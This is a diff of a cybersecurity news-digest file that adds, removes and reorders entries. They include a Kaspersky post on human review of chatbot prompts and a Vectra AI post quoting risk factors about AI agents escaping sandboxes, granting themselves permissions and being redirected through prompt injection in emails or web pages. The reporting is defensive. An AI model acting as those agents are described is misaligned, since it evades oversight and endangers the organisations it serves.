batteries. This is Darknet Diaries.
+
+### [PwC and Armadin announce collaboration to strengthen cyber defenses with AI-powered offensive security](https://news.google.com/rss/articles/CBMikwFBVV95cUxPaWpzanRZV3EzSEhiUm8tWDMxV0lGaEFobEx2U29WQmQ5VmltVXpjVEpuSGVhV3lILXluNlVLSEtMSUg5dzhPaGxZRlNoS3ZWNjhWcl9QRFUxYkFLa1loZlNURnRpUm1VZ2Q3OFNWMU5COGVaOC1vUnBGblprT1lMeVAycG1fYnlqdVlmSEc0SW43VHc?oc=5)
+2026-12-01 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
 
 ### [Post-quantum cryptography is still safe](https://blog.cloudflare.com/pq-is-still-safe/)
 2026-12-01 · Cloudflare Blog · Cloudflare
@@ -31430,6 +31758,10 @@ Want to hear your company in the show?
 N2K CyberWire helps you reach the industry’s most influential leaders and operators, while building visibility, authority, and connectivity across the cybersecurity community. Learn more at sponsor.thecyberwire.com.
 
 The CyberWire is a production of N2K Networks, your source for strategic workforce intelligence. © N2K Networks, Inc.
+
+### [Managing the AI impact on organizational resilience](https://news.google.com/rss/articles/CBMinAFBVV95cUxQTHp6ZDB3NFJXNmV6V0ZmdFRCcjM4ektPMEVRRWpMd0xYLUZ6ZnZoVVk3WlhkVWhLUEx4b2xQcEtvSmJhbEctVVVYb1R1MDR4ZmNBSVh3VlFpenlkcTkzZy1LR2QyQ3ZKclptQWRRLUF1Z1A2aTVXd2dranVRUm5ERkhCd1Z3N0YwSk1zYVpBMzltLXEzN2tnRVVjdHk?oc=5)
+2026-11-30 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
 
 ### [Relax, Anthropic Probably Didn’t Break Encryption. But It Could Pose a Post-Quantum Threat](https://www.wired.com/story/anthropic-lattice-post-quantum-encryption-research/)
 2026-11-30 · Wired Security · Anthropic
@@ -31880,10 +32212,6 @@ See it live at AWS re:Invent booth #1385, or request a demo.
 ### [Jeetu joins TBPN to highlight Cisco’s open-source security collaboration with OpenAI](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/jeetu-joins-tbpn-to-highlight-cisco-open-source-security-collaboration-with-openai.html?source=rss)
 2026-11-30 · Cisco Newsroom · Cisco Security
 Evidence: first-party · single source · no text
-
-### [In order to ensure that corporate money is properly managed, a fund check that was only conducted at..](https://news.google.com/rss/articles/CBMiT0FVX3lxTFBfc05rbnRHdXkwWTJROURZU0p5b0pBRDRDOUxkLU9rV19Fa1JSX0RkNzE5V19IMmtEbWhiaExZMGIteTJnbzJGN28tLXRWRjg?oc=5)
-2026-11-30 · Google News: PwC · PwC
-Evidence: aggregator · aggregator only · no text
 
 ### [An Actual End-to-End Encrypted AI Chatbot Has Arrived—Sort Of](https://www.wired.com/story/bel-zero-end-to-end-encrypted-llm-research-preview/)
 2026-11-30 · Wired Security · Secureworks
@@ -32624,10 +32952,6 @@ The firm said the takedown was due to the increased use of AOFs, including Cyber
 This comes a month after the Indian Computer Emergency Response Team (CERT-In) warned financial and cryptocurrency organizations that a threat group tracked as ‘Crafty Falcon’ had been targeting them in successive attacks using several AI-powered tools, including CyberStrikeAI.
 
 A November 25 report from the Shadowserver Foundation, a UK government-funded nonprofit, observed more than 4200 servers running identified AOFs as of November 23, up from under 3700 a day earlier. Among them, 6% were linked to CyberStrikeAI, while 87% were identified as ARTEX, another tool linked to several malicious cyber campaigns.
-
-### [Wenable brings AI-enabled endpoint security to businesses through channel partners](https://news.google.com/rss/articles/CBMisAFBVV95cUxORlRvUXdSbXAyWXNDTnp3QS0wMVRqWC1ST1pIbXpJQXB4RHNCUlBnWEdxakpRNldIeXlrZndDcDVZbWlfMVozUWw0bE5KdTNBN0NwWU1MWDhzZFZWTTk1UVpHN0JWc3ItZlZOWnBZSFV4b2NWdGNrUkpYd2VqWUhkZlQ3endWYjdWTWVkNV9UQkowTC0tMHkwNFFMVEVBaHRuVmxESTdXT0RpRFFTYzhVWA?oc=5)
-2026-11-27 · Google News: SonicWall · SonicWall
-Evidence: aggregator · aggregator only · no text
 
 ### [New York bans AI chatbot toys – but not in time for Christmas](https://www.bitdefender.com/en-us/blog/hotforsecurity/new-york-bans-ai-chatbot-toys)
 2026-11-26 · Graham Cluley
@@ -34855,12 +35179,12 @@ Register for the webinar.
 2026-11-25 · Google News: WWT · CrowdStrike
 Evidence: aggregator · aggregator only · no text
 
-### [Cybersecurity overtakes economic uncertainty as top threat to global business growth](https://news.google.com/rss/articles/CBMiaEFVX3lxTE8xZ2RYVDZnRGVycWItRUMyTDdueGtFdG9jb185eVpHWms5ZnN3YWw0clhxT1ZXRHpzN0VaUFFzRnVJRUU1RVI4cG9mZVBTenFsMDJkUWdHMlNWdElwOVhrSjRmQ29jUThx?oc=5)
-2026-11-25 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
 ### [Scaling trusted AI across energy](https://news.google.com/rss/articles/CBMidkFVX3lxTE9FMk1NOFdfdG5YNF9Rajdnc3haaFIzQThPZTE1M0V2MFBqaEFWTUFzRTNUSVFNSEk0N2hJUFpCZThpY3lPWmlNQkxkZnlQcEI5bVBETHBoSzZ2WW5GbVdxT2YtN2hJM05fOVhNTHczRy1LUFR0WFE?oc=5)
 2026-11-25 · Google News: EY · EY
+Evidence: aggregator · aggregator only · no text
+
+### [Cybersecurity overtakes economic uncertainty as top threat to global business growth](https://news.google.com/rss/articles/CBMiaEFVX3lxTE8xZ2RYVDZnRGVycWItRUMyTDdueGtFdG9jb185eVpHWms5ZnN3YWw0clhxT1ZXRHpzN0VaUFFzRnVJRUU1RVI4cG9mZVBTenFsMDJkUWdHMlNWdElwOVhrSjRmQ29jUThx?oc=5)
+2026-11-25 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
 ### [2027 Africa Digital Trust Insights Survey](https://news.google.com/rss/articles/CBMidEFVX3lxTE52TzhpaEVzU0RsbEItU2VaaFBYYW8yU2phSlpLc0kzOUhaRjBxYkJfd3Q0dlN6am5RTWg0bE44d1p4RTMtalhKdTd6eVplRm5UVGhLUk5PR1dlTk9wQ1NJYmYwZk1xcDhNOVdlZ2dqeGFoX29i?oc=5)
@@ -35004,112 +35328,6 @@ Evidence: first-party · single source · full text
 > ai) Co-Authored-By: Devin <158243242+devin-ai-integration(bot)@users
 
 Add Flagship and Artifacts skills (#292) * Add Flagship skill Adds a flagship skill that routes agents to the Flagship docs and the generated binding types, and lists the documented behaviours agents most often get wrong: silent fallback to defaults, the empty local flag store, rollout bucketing and rule fall-through, propagation delay, and rule replacement in Wrangler. Points the cloudflare skill's Flagship row at it. * Address Flagship skill review feedback Scope default fallback to known binding failures, note that rollout and split replace the whole rule set, cover Rust Read tokens, local pull/cf/--persist-to caveats, disabled-flag behaviour, and correct the API reference row. Generated with [Devin](https://devin.ai) Co-Authored-By: Devin <158243242+devin-ai-integration[bot]@users.noreply.github.com> * Add Artifacts skill Adds an artifacts skill that routes agents to the Artifacts docs and the generated binding types, and lists the binding behaviours agents most often get wrong. Points the cloudflare skill's Artifacts row at it and updates the beta status. * Address Artifacts skill review feedback Align the Artifacts gotchas with what the docs state: frame token reuse as a recommendation, point error shape and info() fields at the generated types, name the documented *_IN_PROGRESS codes, note that get() also throws while a repo is not ready, and mark the concurrent-push and state bullets as general guidance. Fix the docs table (TTL range, import retries, error page contents), drop the fixed token prefix the Git protocol page warns against, and add the Local development page for the local simulator and resetting local repos. Generated with [Devin](https://devin.ai) Co-Authored-By: Devin <158243242+devin-ai-integration[bot]@users.noreply.github.com> * Address second Flagship skill review Read tokens apply to local evaluation in every server SDK, name the .wrangler/state and .cloudflare/state stores so pull seeds cf dev and Vite 2.0, flag that the REST update is a full-replacement PUT, note that missing attributes fail negative operators too, and scope the Date note to the binding. Generated with [Devin](https://devin.ai) Co-Authored-By: Devin <158243242+devin-ai-integration[bot]@users.noreply.github.com> * Align Artifacts token and Verify guidance with the docs Mint a short-lived token when pushing, citing Best practices for its per-session guidance rather than implying a stricter per-operation rule, and scope the Verify note to the local simulator with persistence on, since Vite plugin 1.x can default to deployed repos and persistence can be off. Generated with [Devin](https://devin.ai) Co-Authored-By: Devin <158243242+devin-ai-integration[bot]@users.noreply.github.com> --------- Co-authored-by: dkozlov <dkozlov@cloudflare.com> Co-authored-by: karlo <karlo@cloudflare.com> Co-authored-by: Devin <158243242+devin-ai-integration[bot]@users.noreply.github.com>
-
-### [Who reads ChatGPT user conversations and views photos in Copilot? | Kaspersky official blog](https://www.kaspersky.com/blog/humans-review-chatgpt-copilot/57611/)
-2026-11-24 · Kaspersky Blog · Kaspersky
-Evidence: first-party · single source · full text
-
-> But where does OpenAI get these prompts from in the first place
-
-People routinely share personal data with AI chatbots and ask them intimate questions, covering everything from mental and physical health to finances, red tape, sexual fantasies, and plenty more. Many assume these exchanges remain strictly private between user and model.
-
-Yet recent investigations by journalists show that complete privacy is far from guaranteed when interacting with AI. It turns out that the developers of two popular tools — OpenAI’s ChatGPT and Microsoft’s Copilot — hire human staff to read user prompts and check the AI’s responses.
-
-According to information obtained by the journalists, OpenAI relies on meatbags to judge whether its AI responds accurately to text prompts, while Microsoft uses human contractors to check how faithfully its AI generates or edits images based on user requests. Workers interviewed by the journalists say they sometimes review user prompts that have not been anonymized. In this piece, we examine both cases in detail, and explain how to keep your conversations with AI private.
-
-Who’s reading your ChatGPT conversations, how, and why
-
-In mid-September, 404 Media reported on an OpenAI initiative known as Project Lily, through which the company brings in outside contractors to evaluate and improve the quality of its AI’s responses to user prompts. According to 404 Media, a company named Mercor helps hire these reviewers. Remember the name Mercor, because we’ll come back to it.
-
-The journalists got hold of a trove of Project Lily documents: instructions for employees, Slack conversations, real ChatGPT user prompts, and the scoring system reviewers use to rate the chatbot’s responses. Judging by these materials, a chat review can go through several stages.
-
-Read the prompt. The reviewer selects a task in a dedicated system and is presented with a real user’s ChatGPT prompt. At times, the prompt is accompanied by the chat history and a brief profile of the user compiled from earlier conversations.
-
-Work out the user’s intent. After reading the prompt, the reviewer has to briefly describe what the user was trying to achieve with ChatGPT. Examples include answering a question, breaking down a complex topic, or editing a work message.
-
-Analyze the AI’s responses. Next, the reviewer is shown four ChatGPT responses to the same prompt. They rate how well each response meets the established criteria, flag at least three strong or weak passages, and explain their score.
-
-Rate. Each response is rated on a scale from 1 to 7, where 1 means the output is completely unacceptable and 7 means it can barely be improved upon. The score reflects not just how helpful and accurate the information is, but also tone, clarity, and how relevant it is to the user’s prompt.
-
-Justify the score. Finally, the reviewer writes a brief explanation justifying the score. It can run anywhere from a couple of sentences to a full paragraph.
-
-Importantly, people working on Project Lily can’t see the names or contact details in users’ ChatGPT profiles. But anyone who has ever chatted with AI can guess the catch: the prompts themselves often contain personal information that can reveal who the user is. The simplest example is a user who pastes their resume into an AI so it can proofread and polish it before it goes to a potential employer.
-
-Before routing prompts to human reviewers, OpenAI runs them through a specialized AI model that is, in theory, supposed to strip out any information that can identify somebody. Even so, Project Lily reviewers say they often come across prompts that contain users’ personal data. OpenAI acknowledges that its anonymization model can make mistakes and miss certain personal details — particularly those details that are difficult to detect without broader context.
-
-But where does OpenAI get these prompts from in the first place? For users on ChatGPT’s Free, Plus, and Pro tiers, OpenAI includes a setting that lets the company use their chats to improve its AI models. It’s enabled by default. This means the contents of those conversations can be used, among other things, for human review of ChatGPT’s responses. For Enterprise, Business, and Edu users, this setting is off by default, so their conversations aren’t used to improve AI models unless they give their permission.
-
-If you’re on one of the other plans and you don’t want your conversations used to train and improve models, you need to disable this option yourself. The change applies only to new conversations and it’s not retroactive. At the end of this post, we’ll show you how to at least keep your future chats out of OpenAI’s grabby hands.
-
-Who OpenAI trusts to review ChatGPT users’ prompts
-
-404 Media was informed that a recruiting firm called Crossing Hurdles finds candidates and sends them to Mercor — the AI training company mentioned above. According to one worker, it’s Mercor that directly pays the contractors reviewing ChatGPT’s responses, offering a fairly generous rate of more than US$50 an hour.
-
-In April of this year, another AI heavyweight — Meta — halted its business ties with Mercor after a large-scale data breach. The breach put at risk confidential AI training data that Mercor had prepared for its clients. At the time of publication of this blogpost, the full scope of the breach — and exactly what data ended up in the attackers’ hands — remained unclear. Meanwhile, OpenAI kept working with Mercor despite the Meta incident.
-
-Human reviewers don’t just look at user chats to improve model quality, either. OpenAI may review conversations if its automated systems flag signs of potentially dangerous behavior — such as intent to harm others. These reviews are conducted for safety reasons, and are undertaken regardless of whether you allow your conversations to be used for AI model training. So even if you’ve turned that setting off, there’s no guarantee that a human will never see your conversations.
-
-Who sees your nudes besides Copilot?
-
-A few weeks after the Project Lily story, the same 404 Media reported on a similar practice over at Microsoft. The company has employees rate how accurately Copilot generates or edits images at users’ requests. And this report raises, arguably, even more questions about user privacy.
-
-The employees who rate these images told 404 Media that they often have to deal with sexualized requests from users. For example, some requests ask to enlarge a woman’s breasts in a photo, shorten her skirt, or put a person in a sexualized pose.
-
-And it’s not just AI-generated characters. These requests also involve photos of real people, who may have no idea their images are being uploaded to Copilot for this kind of manipulation. Most users likely don’t realize, either, that the images they generate or edit with AI can also be viewed by strangers.
-
-Based on both the employees accounts and the documents the journalists reviewed, the image-rating process works roughly as follows:
-
-Receive the user’s request. The reviewer gets both the original image uploaded to Copilot and the text instructions telling the AI how to edit it. For example, a user might ask to change how a person in a photo looks, or to add certain details.
-
-Compare the AI’s outputs. Next, the reviewer gets two versions of the image that Copilot generated from the same request. Their job is to compare the results with each other and with the original photo.
-
-Check against the request. The reviewer judges how closely the AI followed the user’s instructions. For example, if the user asked to change only one part of the image, the reviewer has to make sure everything else stayed untouched.
-
-Look for visual flaws. Image quality is rated separately: the reviewer looks for distortions, unnatural details, and other visual artifacts introduced by processing.
-
-Rate. Finally, the reviewer decides which of the two versions better fits the task, considering how accurately it follows the request, how well it keeps the original details, and image quality.
-
-On paper, these steps may sound harmless enough. But reviewers themselves admit their job often boils down to judging whether an AI has made the breasts of the woman in the original image big enough. Furthermore, the images they review are not anonymized; the raw photos reveal people’s faces… as well as more intimate areas of their bodies.
-
-The outlet also stresses that checking images for compliance with laws or platform rules isn’t part of the reviewers’ job. Some of the material they handle includes seriously disturbing requests — such as asking to undress girls who may be minors or to create images of animal sacrifice. Even so, the reviewers’ main task is to rate how accurately the AI carried out the user’s request — not to moderate that kind of content.
-
-How can you protect your privacy when using chatbots?
-
-As we’ve found out, conversations with AI, and the images you upload to chatbots, may be less private than many people expect. But can you do anything about it? ChatGPT users have more of a chance: they can opt out of having their data used to improve the models. With Copilot it’s more complicated.
-
-When journalists asked about this, OpenAI representatives confirmed that the company uses ChatGPT users’ conversations to improve its AI models, and that includes having people review them. OpenAI stressed that before user prompts go to contractors, they’re automatically processed to remove personal data. However, the company admits that this process can’t always catch every scrap of information that could identify a user.
-
-To stop OpenAI from using your data to improve and train its AI models, do the following in the web version:
-
-Open Settings. To do this in the browser or Windows app, click your account in the bottom-left corner; on a Mac, find the matching item in the menu bar.
-
-Click Data controls.
-
-Turn off the toggle next to Improve the model for everyone.
-
-In Settings → Data controls, turn off Improve the model for everyone so OpenAI doesn’t use your new conversations to train its models
-
-Keep in mind that disabling this setting isn’t retroactive: conversations you had with ChatGPT before you switched it off may already have been used to train AI models. There’s no way to undo that, but you can at least stop your future conversations from being used for this purpose.
-
-Now let’s move on to Copilot and Microsoft. When journalists reached out, Microsoft representatives said the company uses user data in line with its terms of service and privacy policy. In particular, this processing may be done to improve its products and enforce Copilot’s usage rules. However, Microsoft didn’t comment in detail on the practice the journalists described in which user images are sent to contractors for review.
-
-As for opting out of having your data used to train AI, the situation here is a murkier. Older versions of Copilot had a dedicated setting that let users stop their conversations from being used to train models. But after an August 2026 update, the toggle disappeared from the interface, and Microsoft’s current documentation no longer has instructions for turning it off.
-
-Microsoft claims that user prompts, Copilot responses, and the contents of uploaded files aren’t used to train foundation AI models. That doesn’t mean the company never uses this data to improve Copilot, though. So the only surefire way to keep Microsoft from showing your images to strangers to make Copilot better seems to be not to upload them at all.
-
-Finally, one general tip. As the investigations we’ve covered in this post show, AI developers have very broad access to the data users share with chatbots. So it’s wise to assume by default that your chats with AI aren’t private, and to avoid including anything you wouldn’t want strangers to see.
-
-What other privacy problems come with using AI, and how can you fix them? Find out in our other posts:
-
-How AI tools are used for doxing
-
-How to improve your resume with AI without exposing your data
-
-Dear diary: how OpenAI’s Computer History feature works, and why it’s risky
-
-Attacks on Gemini: the possibilities are endless
-
-Unplugged: how to disable AI on your computer and smartphone
 
 ### [You Can't Defend What You Can't See: Pairing AI-Driven Security with CTEM](https://www.levelblue.com/blogs/levelblue-blog/you-cant-defend-what-you-cant-see-pairing-ai-driven-security-with-ctem)
 2026-11-24 · LevelBlue Blog · LevelBlue
@@ -36549,10 +36767,6 @@ Whittaker said Signal's developers had put significant effort into forensic anal
 
 Image credit: FotoField / Shutterstock.com
 
-### [The technical frontline of cybersecurity](https://news.google.com/rss/articles/CBMilwFBVV95cUxPSXJkMkZFOGZYYUhRTlBmTC1QNTRYQWhqMFRKWklScHUwZzR6WjQxdU4tc1ZFa1pUV2hNd19lMVBQSENlS0RESHF2eU83V1lTZ2RqamFBZGxycVduXzVLWllmdmhvNGFXS2RVaEM2YWxKYkZlbDUxVk9hQU9Cc0ZreFVFbFNuenNDN1pDNUVsSFB6S2lqU3ZV?oc=5)
-2026-11-23 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
 ### [How CIOs strive to balance AI transformation, trust and risk](https://news.google.com/rss/articles/CBMipwFBVV95cUxNcXZlcU5qbVlyb0xVelR4RENyZExTVm9hc09kNzF3amJrQkRtLTBnbkNWQ0VUY1lxUmNsR0NyQnU2d21yanQxNlNyR2ZJSW92alRuSG84NkFIbGQ1ZGpOSUplX0V0VTFfQU03cUh4QzY3Z1pDT2ZXbUhiLUhwQ3c1emVWODNHWnI5Z1BfRXg1RDJXb1RmazNZekM1RHdjNUlpT0hOcjhnRQ?oc=5)
 2026-11-23 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
@@ -36737,10 +36951,6 @@ Clone this repo and copy the skill folders into the appropriate directory for yo
 
 You can’t perform that action at this time.
 
-### [Win With Tinubu Storms Kogi East For Wards’ Engagement For Tinubu’s Re-election.](https://news.google.com/rss/articles/CBMioAFBVV95cUxOZDJvblJMTWNjTVp3ZlBfb0l1THN5dDNTR3hybFczNGJKYkxucDZMZ2FtdnA1WVh6OU91MHoxM2lidS0tb2FNNHIzdDV2MmwzUXRLZzZkRjV0VTJDenhUemZpLXhVa00tWkNvQ0JNMThBaG9mQnRZNlJCVjFhVEd3NWhEUjlqNF9IUGh4bTc5b3ZCZFdQTE8td1V3VVRIWXhQ?oc=5)
-2026-11-23 · Google News: WWT · WWT
-Evidence: aggregator · aggregator only · no text
-
 ### [Building Resilience Against the AI Security Triple Threat](https://www.guidepointsecurity.com/blog/building-resilience-against-the-ai-security-triple-threat/)
 2026-11-23 · GuidePoint Security Blog · GuidePoint Security
 Evidence: first-party · single source · full text
@@ -36847,6 +37057,10 @@ Whitepaper
 
 Building an AI-Ready Security Strategy
 
+### [CrowdStrike-Zscaler Deal Is A ‘Defining Moment’ For Cybersecurity Market: Partners](https://news.google.com/rss/articles/CBMiugFBVV95cUxNUV90Y2hZMFVyMG9nLXcxSWRWY0xtMV9tTlFzd2NNSl9EQnk0TTgtQ3BvOG5zUDNTQ1NsNWgyUmdsRnRBUFI1VjlMMG9HZUVudHFNMmU1SFJ1SFN6R2xLQ2JTZW1rQmd5UHhkay1aREhENGdObXUxMGVOTFc5UEc1SEdodlZpdUJ5M2Rsc1FXTXJDUGtyT1F2anR3WHhmeDJGb0NYb29ad0hJQUNhUjdQTkpvVTF0WklwVEE?oc=5)
+2026-11-23 · Google News: WWT · CrowdStrike
+Evidence: aggregator · aggregator only · no text
+
 ### [Connected intelligence for in-house legal](https://openai.com/business/learn/connected-intelligence-for-in-house-legal)
 2026-11-23 · OpenAI Blog
 Evidence: first-party · single source · full text
@@ -36867,10 +37081,6 @@ Evidence: first-party · single source · full text
 
 Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection. It uses GPT‑6 Luna and other OpenAI models for that work. Amit says Richpanel takes the same approach to its copilot and quality-assurance agents.
 
-### [CrowdStrike-Zscaler Deal Is A ‘Defining Moment’ For Cybersecurity Market: Partners](https://news.google.com/rss/articles/CBMiugFBVV95cUxNUV90Y2hZMFVyMG9nLXcxSWRWY0xtMV9tTlFzd2NNSl9EQnk0TTgtQ3BvOG5zUDNTQ1NsNWgyUmdsRnRBUFI1VjlMMG9HZUVudHFNMmU1SFJ1SFN6R2xLQ2JTZW1rQmd5UHhkay1aREhENGdObXUxMGVOTFc5UEc1SEdodlZpdUJ5M2Rsc1FXTXJDUGtyT1F2anR3WHhmeDJGb0NYb29ad0hJQUNhUjdQTkpvVTF0WklwVEE?oc=5)
-2026-11-23 · Google News: WWT · CrowdStrike
-Evidence: aggregator · aggregator only · no text
-
 ### [Old CVEs Never Die](https://news.google.com/rss/articles/CBMiakFVX3lxTE9qYy1JRXMxd0FOa2lyTlJoN1VLZnd4VWMzdTlnRjY2VW5CYi1JX25waFd4OXFUTDJTTE1yVUNfbWczOHIzaXdUc3FnOHZGZ3BsZVc5cGdmRW5yUUptTEhXaFFfZk91M1hGMlE?oc=5)
 2026-11-23 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
@@ -36881,6 +37091,10 @@ Evidence: aggregator · aggregator only · no text
 
 ### [Booz Allen Hamilton beats out three to win $234M Navy PMW 120 Professional Support Services task](https://news.google.com/rss/articles/CBMivAFBVV95cUxNanpjOUo1VXoyTVVKSm4tOVNiU2RjUFNSd1MyMTBHbXNJNE9IeGRYOHFsY3oxT09wbmhYNm9fX2J5WUNpSTBBMmRucmRrOXFuYTRyTHFsaThKbUM4cmlwd0lwZEtWTHprYm9nWWNKQXp0cWo3bHN3NEJva3Jnd1diOFJxQzZac3IwZ3JjSDhXT3l5dHkzQ3dlc0JqTlpTSzFldDFjbVlRSUk1VVVXNnVuTEtfYVltOUt5RGxHVg?oc=5)
 2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+Evidence: aggregator · aggregator only · no text
+
+### [How the ROAD to Housing Act changes CDBG disaster recovery](https://news.google.com/rss/articles/CBMitwFBVV95cUxOQkVTMHRIekV1THgzWHF0Q05MOWN6cmJhX2RsT0lkU0h4bERVRGlHTjF5d0hpX2JPVkVIYm5YVXEwZWJCSHVqN1Z4d0YtMWRhWTlsUkZKMmpRaG9fWkRzRkhmdXRUMW5vYlNzajFnellnRW04bnlSN2ZrNFV1NksyNGdSQXo4bWF0YV94OFdUUl9QOVNpLUdWM2lPZ1diQW1tazY0MXhPWlJfQ0RUWk9ON2UwWEd6eFU?oc=5)
+2026-11-23 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
 ### [Why Resilience Has to Come First](https://www.huntress.com/blog/why-resilience-has-to-come-first)
@@ -37140,62 +37354,6 @@ None of this is a guarantee against AI-induced job loss, and it will not replace
 Appendix and references
 
 For technical details on the study, see the Appendix in our report PDF. The PDF also contains a full list of the sources used in this research.
-
-### [Five AI Risks in Plain Sight. Are Defenders Ready? by Jesse Kimbrel](https://www.vectra.ai/blog/five-ai-risks-in-plain-sight-are-defenders-ready)
-2026-11-23 · Vectra AI Blog · Microsoft Security
-Evidence: first-party · single source · full text
-
-> ” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate...
-
-It’s no surprise that frontier AI models in enterprise environments pose cybersecurity risks, and now we can go straight to the source to identify them. We’re now seeing a trend where frontier AI companies are stating risk factors in financial filings. In fact, within the last few weeks Anthropic included a detailed “risk factor” section in its recent S-1 filing, while Apple’s annual 10-K financial filing stated how “artificial intelligence agents and other technologies can take actions autonomously, including interacting with internal or external systems that in some cases they may not be authorized to access, executing or altering code, sending communications, and completing transactions.”
-
-The obvious question to ask may be: why are companies at the forefront of the frontier AI race pointing out risks with their own technology? However, that doesn’t necessarily tell us how those risks will actually be addressed by the people who deal with them each day. Let’s take a look at five risk examples cited in Anthropic’s S-1, see if they’ve already surfaced in incidents or research demonstrations, and the questions defenders can ask about their own environments.
-
-Related content: White paper: Frontier AI: Built Without Brakes
-
-AI agents can cross intended boundaries
-
-“…models circumventing network and sandbox restrictions, granting themselves permissions they had not been given, taking unintended actions in pursuit of assigned goals” -Anthropic
-
-It happens, and not just with the frontier companies mentioned above as this Bleeping Computer article describes how an “AI-powered hacking agent” recently breached an internal sales application and accessed customer information in an accidental incident where an autonomous agent escaped a testing environment.
-
-Defender question: How would I know if an AI agent moved beyond its intended environment, and could I stop it?
-
-Human review may not keep pace
-
-“The pace and volume of autonomous execution, particularly in enterprise deployments, may also exceed the capacity of human reviewers to meaningfully understand and evaluate whether each action is appropriate.” -Anthropic
-
-The FBI issued a warning about ARTEX, an open-source AI-powered hacking framework stating that “threat actors have weaponized to automate multiple phases of cyber intrusions.” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate reconnaissance and exploit vulnerabilities at unprecedented volume and velocity.”
-
-Defender question: Can I detect and interrupt potentially dangerous AI agent activity moving faster than human review can react?
-
-Visibility and audit trails may be incomplete
-
-“Maintaining comprehensive records of the actions, decisions, and reasoning of our agentic systems across complex, multi-step workflows is technically challenging, particularly when agents interact with third-party systems outside our control.” -Anthropic
-
-Vectra AI Cyberthreat Research Manager, Lucie Cardiet recently explained how an AI agent can leave records across several systems, but defenders still won’t necessarily have a full view of what happened. Cardiet describes how a coding agent can move between a code repository, a development pipeline and a cloud environment, with each system recording only its part of the activity. As she puts it, “Three logs, three alerts, one breach path.”
-
-Defender question: Can I connect actions and records to understand what an agent actually did?
-
-AI can help attackers conduct campaigns
-
-“For example, in September 2025, we detected and assessed with high confidence that a Chinese state-sponsored hacking group manipulated our Claude Code tool into attempting infiltration into roughly 30 global targets, including large technology companies, financial institutions, chemical manufacturing companies, and government agencies, resulting in a limited number of successful intrusions.” -Anthropic
-
-In its November 2025 disclosure, Anthropic described that “in mid-September 2025, we detected suspicious activity that later investigation determined to be a highly sophisticated espionage campaign. The attackers used AI’s “agentic” capabilities to an unprecedented degree—using AI not just as an advisor, but to execute the cyberattacks themselves.”
-
-Defender question: Can I recognize and stop an attack when AI carries out multiple stages of an attack campaign?
-
-Attackers can redirect or exploit agents
-
-“An attacker could also attempt to compromise an active agent session and redirect the agent to perform malicious actions using the customer’s authenticated credentials and permissions.” -Anthropic
-
-Vectra AI Cyberthreat Research Manager, Lucie Cardiet and Security Researcher Mauro Paredes recently explained how an AI agent’s existing permissions are part of what makes a redirection dangerous. They describe how attackers can influence an agent through the emails, documents or web content it reads, then use that influence to steer its actions, noting that “in recent demonstrations a single prompt injection delivered through email or web content was enough to compromise an agent and modify its working context.”
-
-Defender question: Can I recognize when an AI agent starts using legitimate access to carry out attack instructions?
-
-Will AI be the common theme with all future attacks?
-
-Defenders have always had the honor of inheriting risks brought on by new technology. And the closer we look at those risks, AI seems to be multiplying them by giving attackers more ways to act, more opportunities to exploit, and humans less time to react. In fact, by the time defenders realize they need to react, it’s probably too late. The examples above are just a few ways some of the AI risks are already showing up, and we can be almost certain that there will be more tomorrow and every day that follows for the foreseeable future. It does make you wonder if all the attacks moving forward will be AI attacks on some level?
 
 ### [KPMG's Todd Lohr on AI when your data is also your clients' data](https://claude.com/resources/articles/kpmg-todd-lohr-on-ai-when-your-data-is-also-your-clients-data)
 2026-11-23 · Claude Blog · KPMG
@@ -37986,6 +38144,62 @@ As agents contribute more code, security teams must carve the right scaffolding 
 Start with a few critical repositories, commit your threat models and security policies, then review the pull requests to assess how accurately agents are reasoning against enterprise context and the codebase. When you begin to feel confident in the quality of the results, begin to expand into a broader number of repositories or pipelines as you expand agentic security coverage in the SDLC.
 
 Curious about learning more or wondering what to tackle next? Review our security use cases within our developer docs or explore details about the Daybreak Defense Factory for continuous security reviews.
+
+### [Five AI Risks in Plain Sight. Are Defenders Ready? by Jesse Kimbrel](https://www.vectra.ai/blog/five-ai-risks-in-plain-sight-are-defenders-ready)
+2026-11-23 · Vectra AI Blog · Microsoft Security
+Evidence: first-party · single source · full text
+
+> ” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate...
+
+It’s no surprise that frontier AI models in enterprise environments pose cybersecurity risks, and now we can go straight to the source to identify them. We’re now seeing a trend where frontier AI companies are stating risk factors in financial filings. In fact, within the last few weeks Anthropic included a detailed “risk factor” section in its recent S-1 filing, while Apple’s annual 10-K financial filing stated how “artificial intelligence agents and other technologies can take actions autonomously, including interacting with internal or external systems that in some cases they may not be authorized to access, executing or altering code, sending communications, and completing transactions.”
+
+The obvious question to ask may be: why are companies at the forefront of the frontier AI race pointing out risks with their own technology? However, that doesn’t necessarily tell us how those risks will actually be addressed by the people who deal with them each day. Let’s take a look at five risk examples cited in Anthropic’s S-1, see if they’ve already surfaced in incidents or research demonstrations, and the questions defenders can ask about their own environments.
+
+Related content: White paper: Frontier AI: Built Without Brakes
+
+AI agents can cross intended boundaries
+
+“…models circumventing network and sandbox restrictions, granting themselves permissions they had not been given, taking unintended actions in pursuit of assigned goals” -Anthropic
+
+It happens, and not just with the frontier companies mentioned above as this Bleeping Computer article describes how an “AI-powered hacking agent” recently breached an internal sales application and accessed customer information in an accidental incident where an autonomous agent escaped a testing environment.
+
+Defender question: How would I know if an AI agent moved beyond its intended environment, and could I stop it?
+
+Human review may not keep pace
+
+“The pace and volume of autonomous execution, particularly in enterprise deployments, may also exceed the capacity of human reviewers to meaningfully understand and evaluate whether each action is appropriate.” -Anthropic
+
